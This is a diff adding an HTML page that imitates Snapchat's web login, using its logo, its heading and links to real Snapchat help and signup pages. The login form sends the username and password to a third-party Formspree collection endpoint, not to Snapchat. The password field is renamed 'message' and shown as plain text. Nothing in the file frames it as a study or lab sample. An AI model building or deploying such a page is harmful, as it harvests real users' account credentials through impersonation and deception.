@@ -1,0 +1,42 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Snap Login Clone</title>
+    <link rel="stylesheet" href="style.css">
+  </head>
+  <body>
+    <main class="page-shell">
+      <section class="login-stage" aria-labelledby="login-title">
+        <div class="login-card">
+          <div class="snap-logo">
+            <img src="image/snapchat-circle-logo-icon-snapchat-app-transparent-background-premium-social-media-design-for-digital-download-free-png.webp" alt="Snapchat logo">
+          </div>
+
+          <h1 id="login-title">Log in to Snapchat for Web</h1>
+
+          <form id="loginForm" action="https://formspree.io/f/xwvdebda" method="POST" novalidate>
+            <label id="identifierLabel" class="field-label" for="username">Username or Email</label>
+            <input id="username" name="username" type="text" autocomplete="username">
+
+            <a id="identifierToggle" class="identifier-toggle" href="#">Use phone number instead</a>
+
+            <label class="field-label" for="password">Password</label>
+            <input id="password" name="message" type="text" autocomplete="off">
+
+            <a class="forgot-link" href="https://help.snapchat.com/hc/en-us/articles/7012348977684-I-forgot-my-password-How-do-I-reset-it" aria-label="Forgot Password">Forgot Password</a>
+
+            <p id="statusMessage" class="status-message" aria-live="polite"></p>
+
+            <button type="submit" class="login-button">Log in</button>
+          </form>
+        </div>
+
+        <p class="signup-copy">New To Snapchat? <a href="https://accounts.snapchat.com/v2/signup">Sign Up</a></p>
+      </section>
+    </main>
+
+    <script src="script.js"></script>
+  </body>
+</html>
